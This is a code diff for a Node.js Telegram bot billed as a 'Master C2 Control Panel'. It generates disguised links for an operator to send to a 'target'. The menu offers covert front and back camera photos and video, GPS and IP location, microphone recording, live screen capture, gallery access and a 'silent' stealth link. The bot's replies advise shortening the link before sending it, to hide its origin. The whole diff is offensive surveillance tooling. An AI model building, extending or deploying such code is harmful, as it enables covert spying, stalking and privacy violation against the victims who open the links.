@@ -4,32 +4,26 @@ const bot = new Telegraf(process.env.BOT_TOKEN);
 const DOMAIN = `https://myc2bot.vercel.app`;
 
 const menu = Markup.inlineKeyboard([
-  [Markup.button.callback('📸 Front Cam Link', 'link_cam_front'), Markup.button.callback('📸 Back Cam Link', 'link_cam_back')],
-  [Markup.button.callback('📍 Live Location (IP)', 'link_loc'), Markup.button.callback('🎤 Mic Record Link', 'link_mic')],
-  [Markup.button.callback('🖥️ Screen Share Link', 'link_screen'), Markup.button.callback('📁 Gallery Link', 'link_gallery')],
-  [Markup.button.callback('🕵️ Stealth Background Link', 'link_stealth')]
+  [Markup.button.callback('📸 Front Cam (Photo)', 'link_cam_front'), Markup.button.callback('📸 Back Cam (Photo)', 'link_cam_back')],
+  [Markup.button.callback('🎥 Front Video (5s)', 'link_vid_front'), Markup.button.callback('🎥 Back Video (5s)', 'link_vid_back')],
+  [Markup.button.callback('📍 GPS Location', 'link_loc_gps'), Markup.button.callback('📍 IP Location', 'link_loc_ip')],
+  [Markup.button.callback('🎤 Mic (10s)', 'link_mic_10'), Markup.button.callback('🎤 Mic (30s)', 'link_mic_30')],
+  [Markup.button.callback('🖥️ Live Screen', 'link_screen'), Markup.button.callback('📁 Gallery Access', 'link_gallery')],
+  [Markup.button.callback('🔗 Stealth Link (Silent)', 'link_stealth')]
 ]);
 
 bot.start((ctx) => {
-  ctx.reply('🎯 *Master C2 Link Generator*\nSelect an option to generate a dedicated link:', { parse_mode: 'Markdown', ...menu });
+  ctx.reply('🎯 *Master C2 Control Panel*\nSelect a specific link to generate:', { parse_mode: 'Markdown', ...menu });
 });
 
 bot.on('callback_query', async (ctx) => {
   const action = ctx.callbackQuery.data;
   const token = 't_' + Math.random().toString(36).substring(2, 7);
   
-  // Determine the mode based on button clicked
-  let mode = '';
-  if (action === 'link_cam_front') mode = 'cam_front';
-  if (action === 'link_cam_back') mode = 'cam_back';
-  if (action === 'link_loc') mode = 'loc';
-  if (action === 'link_mic') mode = 'mic';
-  if (action === 'link_screen') mode = 'screen';
-  if (action === 'link_gallery') mode = 'gallery';
-  if (action === 'link_stealth') mode = 'stealth';
+  let mode = action.replace('link_', '');
+  let link = `${DOMAIN}/?t=${token}&mode=${mode}`;
 
-  const link = `${DOMAIN}/?t=${token}&mode=${mode}`;
-  ctx.reply(`🔗 *Link generated for: ${mode}*\n\nSend this to target:\n\`${link}\`\n\n_Note: Shorten it using bit.ly before sending._`, { parse_mode: 'Markdown' });
+  ctx.reply(`🔗 *Link for ${mode} generated:*\n\n\`${link}\`\n\n_Shorten it before sending to target._`, { parse_mode: 'Markdown' });
   ctx.answerCbQuery('Link Generated!');
 });
 
